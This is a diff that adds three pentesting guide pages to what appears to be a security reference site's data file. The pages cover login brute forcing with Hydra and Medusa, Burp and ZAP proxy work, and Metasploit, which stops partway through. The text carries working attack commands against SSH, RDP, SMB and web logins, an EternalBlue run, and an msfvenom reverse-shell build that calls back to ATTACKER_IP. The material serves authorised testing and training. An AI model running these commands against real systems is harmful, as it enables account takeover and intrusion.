@@ -18091,6 +18091,793 @@
    "commandCount": 6
   },
   {
+   "slug": "login-bruteforce",
+   "title": "Login Brute Forcing — Hydra & Medusa",
+   "navTitle": "",
+   "icon": "🔑",
+   "sector": "web",
+   "group": "web",
+   "groupLabel": "Web Attacks",
+   "kind": "web",
+   "order": 110,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "bruteforce"
+   ],
+   "description": "brute forcing is the last resort after enumeration, not the first move. A valid username from the web app, a password policy you understand, and the right failure signature turn an impossible guessing problem into a few thousand requests. This page covers finding the login surface, testing defaults and username-as-password, building a small targeted list, driving Hydra and Medusa, and stopping before you lock the account.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "login-bruteforce-detect-the-login-surface",
+     "title": "Detect the login surface",
+     "rawTitle": "Detect the login surface",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "login-bruteforce-01",
+       "n": "01",
+       "title": "Baseline the login and read its failure",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -i \"http://<TARGET_IP>/login\" | head -30\ncurl -sS -i -d \"username=admin&password=wrongpass\" \"http://<TARGET_IP>/login\" | grep -Ei \"invalid|incorrect|failed|HTTP/|location\"\ncurl -sS -i -d \"username=admin&password=wrongpass\" \"http://<TARGET_IP>/login\" -o /dev/null -w \"%{http_code}\\n\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the form field names, the failure string, and whether a bad login returns `200` with an error or a `302` back to the form. Both are usable, but the rule must match.",
+        "decision": "the failure is a string → use `F=` in Hydra. Failure is a redirect → use `S=` or compare the absence of a session cookie.",
+        "next": "Step 02.",
+        "mistake": "matching `S=200`. Almost every response is 200, including failures, so Hydra reports every attempt as a hit.",
+        "evidence": "the form HTML, the failure string or status, and the field names (`username`, `pass`, `user`, `pwd` vary)."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "bruteforce",
+       "tags": [
+        "bruteforce"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "login-bruteforce-02",
+       "n": "02",
+       "title": "Try defaults and username-as-password first",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# never a waste: empty password and password == username\nmedusa -h <TARGET_IP> -U users.txt -e ns -M ssh -v 4\nhydra -l admin -p admin <TARGET_IP> ssh -t 4\ncurl -sS -i -d \"username=admin&password=admin\" \"http://<TARGET_IP>/login\" | grep -Ei \"invalid|incorrect|dashboard|logout\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`(empty)` or `user:user` succeeding, or a dashboard/logout link after the default pair.",
+        "decision": "a default works → log in and enumerate the app. Nothing → build a list from what the app already told you (Step 03).",
+        "next": "Step 03.",
+        "mistake": "skipping this and launching rockyou. Defaults and username-as-password are common enough to test in seconds.",
+        "evidence": "the credential pair, the service, and the response that proves the login."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "bruteforce",
+       "tags": [
+        "bruteforce"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "login-bruteforce-03",
+       "n": "03",
+       "title": "Build a small, targeted credential list",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# usernames harvested from the app, not guessed\ncurl -sS \"http://<TARGET_IP>/wp-json/wp/v2/users\" | jq -r '.[].slug' > users.txt\n# words that appear on the site itself\ncewl -d 2 -m 5 -w site-words.txt \"http://<TARGET_IP>/\"\n# short policy guesses around a discovered name\nprintf '%s\\n' 'Summer2026!' 'Winter2026!' 'Company123!' > policy-guesses.txt\nwc -l users.txt site-words.txt policy-guesses.txt"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a handful of plausible usernames and a password list small enough to finish inside the engagement window.",
+        "decision": "the policy is known (length, rotation, complexity) → generate around it. Unknown → try a short common list before rockyou.",
+        "next": "Step 04.",
+        "mistake": "brute forcing a user list you invented. A username found in an API, author archive, or email is worth more than a thousand guesses.",
+        "evidence": "where each username came from, the password policy, and the final list sizes."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "bruteforce",
+       "tags": [
+        "bruteforce"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "login-bruteforce-attack-the-login",
+     "title": "Attack the login",
+     "rawTitle": "Attack the login",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "login-bruteforce-04",
+       "n": "04",
+       "title": "Hydra against a web form",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "hydra -l admin -P passwords.txt <TARGET_IP> http-post-form \\\n  \"/login:username=^USER^&password=^PASS^:F=Invalid credentials\" -t 4 -f -V\nhydra -L users.txt -P passwords.txt <TARGET_IP> http-post-form \\\n  \"/login:username=^USER^&password=^PASS^:S=302\" -t 4 -f\nhydra -l admin -P passwords.txt <TARGET_IP> http-post-form \\\n  \"/login:username=^USER^&password=^PASS^:F=Invalid:H=Cookie\\: session=abc123\" -t 4 -f"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "the login form fields, the failure string, and a short credential list. Brute forcing is noisy and can lock accounts; confirm the policy in Step 01.",
+        "lookFor": "`[200][http-post-form] host:... login:... password:...`, then a login you can reproduce by hand.",
+        "decision": "a hit → log in and move on. Constant false positives → the failure rule is wrong; re-check Step 01. Lockout messages → stop and slow down.",
+        "next": "authenticated enumeration, or Step 06 to verify.",
+        "mistake": "leaving `-t 16` on a small app. Four threads is enough; high concurrency causes lockouts and dropped connections.",
+        "evidence": "the full Hydra command, the hit, and a manual login with the same pair."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "bruteforce",
+       "tags": [
+        "bruteforce"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "login-bruteforce-05",
+       "n": "05",
+       "title": "Basic auth and network services",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "hydra -L users.txt -P passwords.txt <TARGET_IP> http-get -f -t 4\nhydra -L users.txt -P passwords.txt <TARGET_IP> ssh -t 4 -f\nhydra -L users.txt -P passwords.txt -s 2121 <TARGET_IP> ftp -t 4 -f\nhydra -l administrator -P passwords.txt <TARGET_IP> rdp -t 2 -f\nmedusa -h <TARGET_IP> -U users.txt -P passwords.txt -M smb -t 2 -f"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "service-specific success lines, then a real login with `ssh`, `ftp`, `xfreerdp` or `netexec`.",
+        "decision": "SSH works → use the shell. SMB works → check shares and local admin rights. RDP works → move to the Windows workflow.",
+        "next": "the matching service page (SSH, SMB, RDP, WinRM).",
+        "mistake": "running high thread counts against SSH or RDP. OpenSSH `MaxStartups` and NLA timeouts will drop attempts and produce false negatives.",
+        "evidence": "the service, the credential, and the successful protocol login."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "bruteforce",
+       "tags": [
+        "bruteforce"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "login-bruteforce-06",
+       "n": "06",
+       "title": "Verify, then stop",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -c cookies.txt -d \"username=<USERNAME>&password=<PASSWORD>\" \"http://<TARGET_IP>/login\" -L | grep -Ei \"logout|dashboard\"\nsshpass -p '<PASSWORD>' ssh <USERNAME>@<TARGET_IP> 'id'\nnetexec smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' --shares"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a session cookie and authenticated content, `uid=` over SSH, or readable shares over SMB.",
+        "decision": "the credential reproduces by hand → record it and stop the brute force. It does not → it was a false positive; fix the rule before continuing.",
+        "next": "authenticated enumeration on the target service.",
+        "mistake": "treating one tool's hit as truth. Replaying it by hand is the only confirmation that matters.",
+        "evidence": "the manual login, the account's privileges, and the command that proved it."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "bruteforce",
+       "tags": [
+        "bruteforce"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "login-bruteforce-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "Failure string known",
+         "Hydra `F=` rule (Step 04)",
+         "Use `S=200`"
+        ],
+        [
+         "Failure is a redirect",
+         "`S=302` or cookie check",
+         "Assume every redirect is success"
+        ],
+        [
+         "Usernames found in the app",
+         "Small targeted list (Step 03)",
+         "Guess a user list"
+        ],
+        [
+         "Default or `user:user` works",
+         "Stop and log in (Step 02)",
+         "Keep brute forcing"
+        ],
+        [
+         "Lockout message appears",
+         "Stop, slow down, use discovered creds",
+         "Raise the thread count"
+        ],
+        [
+         "Hit from Hydra",
+         "Replay by hand (Step 06)",
+         "Report it unverified"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "login-bruteforce-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "Every attempt is a hit",
+         "Failure rule matches failures",
+         "Use `F=` with the exact string"
+        ],
+        [
+         "No hits but creds are valid",
+         "Field names or encoding wrong",
+         "Capture the real request in a proxy"
+        ],
+        [
+         "`302` on every try",
+         "App redirects failures too",
+         "Match the `Location` or a cookie"
+        ],
+        [
+         "SSH attempts drop",
+         "`MaxStartups`",
+         "`-t 4` or lower"
+        ],
+        [
+         "RDP is slow or times out",
+         "NLA / CredSSP",
+         "`-t 2`, longer timeout"
+        ],
+        [
+         "Account locked",
+         "Too many attempts",
+         "Stop, wait, use another account"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "login-bruteforce-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The login URL, field names, and exact failure signature.",
+        "Where usernames came from and the password policy.",
+        "The brute-force command, thread count, and list sizes.",
+        "The hit and the manual login that reproduced it.",
+        "The account's privileges and any lockout observed."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "login-bruteforce-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`hydra -h`, `man hydra`, `medusa -h`.",
+        "Hydra:",
+        "Medusa:",
+        "OWASP authentication cheat sheet:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "login-bruteforce-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `hydra`. `medusa` is not installed here, so its steps name the package and the equivalent Hydra form. No target was contacted, so every step is **Documented**. Success rules, lockout behaviour and thread limits are environment dependent; Steps 04–06 are **Advanced** and generate authentication traffic."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 6,
+   "commandCount": 6
+  },
+  {
+   "slug": "web-proxies",
+   "title": "Web Proxies — Burp Suite & ZAP",
+   "navTitle": "",
+   "icon": "🕸️",
+   "sector": "web",
+   "group": "web",
+   "groupLabel": "Web Attacks",
+   "kind": "web",
+   "order": 120,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "proxy"
+   ],
+   "description": "a proxy is where a request stops being a page and becomes something you can edit. Scope the target, trust the proxy CA so HTTPS is readable, intercept one request, then replay and mutate it. The same listener also routes `curl`, `ffuf` and `sqlmap`, so browser work and CLI work share one history that becomes your evidence.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "web-proxies-detect-and-scope-the-target",
+     "title": "Detect and scope the target",
+     "rawTitle": "Detect and scope the target",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "web-proxies-01",
+       "n": "01",
+       "title": "Start the listener and prove the route",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ss -tulnp | grep -E \"8080|8081\"\ncurl -x http://127.0.0.1:8080 -sS -I \"http://<TARGET_IP>/\"\ncurl -x http://127.0.0.1:8080 -k -sS -I \"https://<TARGET_IP>/\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the proxy port listening, and the target's headers arriving through it. Burp defaults to `8080`, ZAP to `8080` or `8090`.",
+        "decision": "traffic flows → Step 02. `connection refused` → the proxy is not running or the port is wrong; fix that before touching the browser.",
+        "next": "Step 02.",
+        "mistake": "setting the browser proxy but not the scope. Out-of-scope traffic fills the history and can leave the ruleset during an exam.",
+        "evidence": "the listening port, the proxied request, and the scope entry for `<TARGET_IP>`."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "proxy",
+       "tags": [
+        "proxy"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "web-proxies-02",
+       "n": "02",
+       "title": "Trust the proxy CA for HTTPS",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS http://127.0.0.1:8080/cert -o burp_cacert.der\nopenssl x509 -inform DER -in burp_cacert.der -out burp_cacert.pem\nsudo cp burp_cacert.pem /usr/local/share/ca-certificates/burp.crt\nsudo update-ca-certificates\ncurl --cacert burp_cacert.pem -x http://127.0.0.1:8080 -sS -I \"https://<TARGET_IP>/\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "no TLS warning, and a decrypted request in the proxy history. For ZAP, export the root certificate from the options and import it the same way.",
+        "decision": "HTTPS decrypts → Step 03. Certificate errors persist → the browser is using its own store; import the CA into the browser profile as well.",
+        "next": "Step 03.",
+        "mistake": "installing the CA only system-wide. Firefox and Burp's embedded browser each have their own trust store.",
+        "evidence": "the CA fingerprint, the trust-store install, and one decrypted HTTPS request."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "proxy",
+       "tags": [
+        "proxy"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "web-proxies-intercept-and-modify",
+     "title": "Intercept and modify",
+     "rawTitle": "Intercept and modify",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "web-proxies-03",
+       "n": "03",
+       "title": "Intercept one request and change it",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# the same edit, without a GUI, is a plain curl request\ncurl -sS -x http://127.0.0.1:8080 -X POST \"http://<TARGET_IP>/api/profile\" \\\n  --data \"role=user\" -o baseline.html\ncurl -sS -x http://127.0.0.1:8080 -X POST \"http://<TARGET_IP>/api/profile\" \\\n  --data \"role=admin\" -o modified.html\ndiff <(grep -oE '\"(role|admin|user)\"' baseline.html) <(grep -oE '\"(role|admin|user)\"' modified.html)"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "the proxy is scoped and the CA is trusted. Intercept pauses the browser; turn it off when you are done.",
+        "lookFor": "the request paused in the proxy, the edited parameter forwarded, and a different response body or status.",
+        "decision": "the server accepts the edit → pursue the parameter (IDOR, mass assignment, access control). Rejected → note the validation and try a different field.",
+        "next": "Step 04.",
+        "mistake": "editing a value the server ignores. Confirm the response actually changes; a 200 with identical HTML proves nothing.",
+        "evidence": "the original request, the modified request, and the differing response."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "proxy",
+       "tags": [
+        "proxy"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "web-proxies-04",
+       "n": "04",
+       "title": "Replay and compare",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -x http://127.0.0.1:8080 \"http://<TARGET_IP>/item?id=1\" -o id1.html\ncurl -sS -x http://127.0.0.1:8080 \"http://<TARGET_IP>/item?id=2\" -o id2.html\ndiff -u id1.html id2.html | head -40\ncurl -sS -x http://127.0.0.1:8080 -b \"session=<COOKIE_VALUE>\" \"http://<TARGET_IP>/admin\" -o admin.html -w \"%{http_code}\\n\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a small, meaningful difference between two identifiers, or a privileged page returning content with a borrowed cookie.",
+        "decision": "one field controls access → the matching page (IDOR, XSS, SQL Injection) for the full exploit. Nothing changes → the parameter is not used.",
+        "next": "the page for the finding, with the proxy history as evidence.",
+        "mistake": "comparing full pages with timestamps and CSRF tokens. Strip those before diffing or the noise hides the change.",
+        "evidence": "both requests, the diff, and the status/body that differs."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "proxy",
+       "tags": [
+        "proxy"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "web-proxies-automate-and-route-tools",
+     "title": "Automate and route tools",
+     "rawTitle": "Automate and route tools",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "web-proxies-05",
+       "n": "05",
+       "title": "Sweep a parameter with Intruder or a loop",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "for id in $(seq 1 50); do\n  code=$(curl -sS -o \"body_$id.html\" -w \"%{http_code}\" \"http://<TARGET_IP>/item?id=$id\")\n  size=$(wc -c < \"body_$id.html\")\n  printf '%s %s %s\\n' \"$id\" \"$code\" \"$size\"\ndone\nffuf -x http://127.0.0.1:8080 -u \"http://<TARGET_IP>/item?id=FUZZ\" -w ids.txt -mc all -fs 0"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a status or body size that stands out from the rest. In Burp Intruder, Sniper on one parameter with a numbers payload does the same.",
+        "decision": "an outlier returns other users' data → IDOR. A different error appears → injection; switch to the matching page.",
+        "next": "the matching exploit page, or Step 06 to route the exploit through the proxy.",
+        "mistake": "using Intruder's default 10 threads against a fragile app. Lower it and set a delay; a crashed service ends the test.",
+        "evidence": "the payload list, the response table, and the outlier body."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "proxy",
+       "tags": [
+        "proxy"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "web-proxies-06",
+       "n": "06",
+       "title": "Route CLI tools through the proxy",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "export http_proxy=\"http://127.0.0.1:8080\" https_proxy=\"http://127.0.0.1:8080\"\ncurl -sS -x http://127.0.0.1:8080 \"http://<TARGET_IP>/\"\nsqlmap -u \"http://<TARGET_IP>/item?id=1\" --proxy=\"http://127.0.0.1:8080\" --batch\nffuf -x http://127.0.0.1:8080 -u \"http://<TARGET_IP>/FUZZ\" -w /usr/share/seclists/Discovery/Web-Content/common.txt -mc 200"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the tool's requests appearing in the proxy history next to the browser's, so the whole engagement sits in one place.",
+        "decision": "the tool honours the proxy → keep it on for the rest of the web work. A tool ignores env vars → pass its explicit proxy flag.",
+        "next": "Step 07.",
+        "mistake": "exporting `http_proxy` for an HTTPS target without also exporting `https_proxy`, or expecting a tool that speaks raw sockets to use it.",
+        "evidence": "the proxy history showing the tool's traffic, and the command with its proxy flag."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "proxy",
+       "tags": [
+        "proxy"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "web-proxies-07",
+       "n": "07",
+       "title": "Save the evidence and clean up",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# CLI-side evidence is the request/response pair itself\ncurl -sS -i -x http://127.0.0.1:8080 \"http://<TARGET_IP>/item?id=1\" > evidence-request.txt\nunset http_proxy https_proxy\nss -tulnp | grep 8080"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a saved request/response with the finding, the proxy project exported, and the proxy switched off afterwards.",
+        "decision": "evidence captured → write the finding with the request, the response, and the impact. Still testing → re-enable the scope entry and continue.",
+        "next": "reporting, or the next target.",
+        "mistake": "leaving intercept on and wondering why the browser hangs, or leaving the proxy configured while scanning unrelated hosts.",
+        "evidence": "the saved request/response, the exported project, and confirmation the proxy is off."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "proxy",
+       "tags": [
+        "proxy"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "web-proxies-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "Traffic not in history",
+         "Proxy or port mismatch",
+         "Reinstall the CA first"
+        ],
+        [
+         "HTTPS shows a warning",
+         "CA not trusted in that browser",
+         "Ignore the warning"
+        ],
+        [
+         "Edited request changes response",
+         "Pursue the parameter (Step 03)",
+         "Stop at the observation"
+        ],
+        [
+         "Two IDs differ only in content",
+         "Replay and diff (Step 04)",
+         "Assume it is IDOR yet"
+        ],
+        [
+         "Outlier in a sweep",
+         "Match the bug class",
+         "Dump every response"
+        ],
+        [
+         "Tool ignores the proxy",
+         "Use its explicit flag",
+         "Assume it is unproxyable"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "web-proxies-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`connection refused`",
+         "Proxy not running",
+         "Start Burp/ZAP, check the port"
+        ],
+        [
+         "Browser hangs",
+         "Intercept is on",
+         "Forward or turn intercept off"
+        ],
+        [
+         "TLS error on every site",
+         "CA missing",
+         "Import the proxy CA into the browser"
+        ],
+        [
+         "Empty history",
+         "Scope excludes the host",
+         "Add `<TARGET_IP>` to scope"
+        ],
+        [
+         "Intruder hits a wall",
+         "Rate limiting or lockout",
+         "Lower threads, add delay"
+        ],
+        [
+         "`sqlmap` bypasses the proxy",
+         "Env only, no flag",
+         "Add `--proxy=`"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "web-proxies-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The proxy port, scope entry, and trusted CA.",
+        "The original and modified request/response pair.",
+        "The replay diff or Intruder/ffuf result table.",
+        "The tool command with its proxy flag and the matching history entry.",
+        "The exported project or saved request/response file."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "web-proxies-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`curl --help`, `man curl`.",
+        "Burp Suite documentation:",
+        "OWASP ZAP:",
+        "ffuf:",
+        "sqlmap:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "web-proxies-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `curl`, `ffuf`, `sqlmap`, `burpsuite` and `zaproxy` packages. The GUI steps name the Burp and ZAP actions; the CLI equivalents are shown so the page stays usable without a browser. No target was contacted, so every step is **Documented**. Proxy ports, CA paths and tool flags are environment dependent; Step 05 is **Advanced** and generates many requests."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 7,
+   "commandCount": 7
+  },
+  {
    "id": "4011e51238b581e089f0d5627050ff81",
    "slug": "exploit-research",
    "title": "Exploit Research & Payload Handling — Complete Command Reference",
@@ -19612,6 +20399,420 @@
    ],
    "stepCount": 15,
    "commandCount": 19
+  },
+  {
+   "slug": "metasploit",
+   "title": "Metasploit Framework — Search, Exploit, Session",
+   "navTitle": "",
+   "icon": "💥",
+   "sector": "exploitation",
+   "group": "exploitation",
+   "groupLabel": "Exploitation & Payloads",
+   "kind": "workflow",
+   "order": 30,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "metasploit"
+   ],
+   "description": "Metasploit is a workflow, not a magic button. Search with filters, inspect the module and its targets, check before firing, choose the payload and catch it, then treat the session like any other shell. The framework saves time on known CVEs and post-exploitation; it does not replace enumeration, and the exam guide limits how much of a target it may carry.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "metasploit-search-and-inspect",
+     "title": "Search and inspect",
+     "rawTitle": "Search and inspect",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "metasploit-01",
+       "n": "01",
+       "title": "Search with filters, not guesses",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "msfconsole -q\nsearch eternalromance\nsearch eternalromance type:exploit\nsearch type:exploit platform:windows cve:2021 rank:excellent\nsearch ms17_010\nsearchsploit --id ms17_010"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a short list of modules whose platform, CVE and rank match the target. `rank:excellent` and `rank:great` are the ones worth trying first.",
+        "decision": "an exploit matches the version → Step 02. Only auxiliary modules → use them for confirmation, then go back to manual exploitation.",
+        "next": "Step 02.",
+        "mistake": "running the first result. A module for the right CVE but the wrong platform or target build fails and looks like a patched host.",
+        "evidence": "the search query, the module path, and the CVE/version it maps to."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "metasploit",
+       "tags": [
+        "metasploit"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "metasploit-02",
+       "n": "02",
+       "title": "Inspect before you run",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "use exploit/windows/smb/ms17_010_eternalblue\ninfo\noptions\nshow targets\nshow payloads\ncheck"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "required options, the default target, compatible payloads, and `check` reporting the host as vulnerable.",
+        "decision": "`check` says vulnerable → Step 03. `check` says safe or cannot check → do not fire blindly; confirm the version another way.",
+        "next": "Step 03.",
+        "mistake": "assuming `check` is harmless. Some modules' check still sends traffic; read the module docs first.",
+        "evidence": "the module path, the options table, the target, and the `check` output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "metasploit",
+       "tags": [
+        "metasploit"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "metasploit-03",
+       "n": "03",
+       "title": "Configure and launch",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "set RHOSTS <TARGET_IP>\nset RPORT 445\nsetg LHOST <ATTACKER_IP>\nsetg LPORT <LOCAL_PORT>\nrun\njobs"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "a confirmed vulnerable target. This sends an exploit; lab or authorised testing only.",
+        "lookFor": "a session opening, or a clear failure with a reason. `setg` makes the attacker address available to later modules in the same console.",
+        "decision": "a session appears → Step 05. No session → read the module output, confirm the target build, and try the alternate target or payload.",
+        "next": "Step 04 if you need a different payload, otherwise Step 05.",
+        "mistake": "setting `LHOST` to `127.0.0.1` or a VPN address the target cannot reach. The target must be able to route back to you.",
+        "evidence": "the module, all options, the run output, and the session id."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "metasploit",
+       "tags": [
+        "metasploit"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "metasploit-04",
+       "n": "04",
+       "title": "Choose the payload and catch it",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "show payloads\nset PAYLOAD windows/x64/meterpreter/reverse_tcp\nset LHOST <ATTACKER_IP>\nset LPORT <LOCAL_PORT>\nexploit"
+        },
+        {
+         "lang": "bash",
+         "code": "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<ATTACKER_IP> LPORT=<LOCAL_PORT> -f exe -o shell.exe\nmsfconsole -q -x \"use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter/reverse_tcp; set LHOST <ATTACKER_IP>; set LPORT <LOCAL_PORT>; run\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
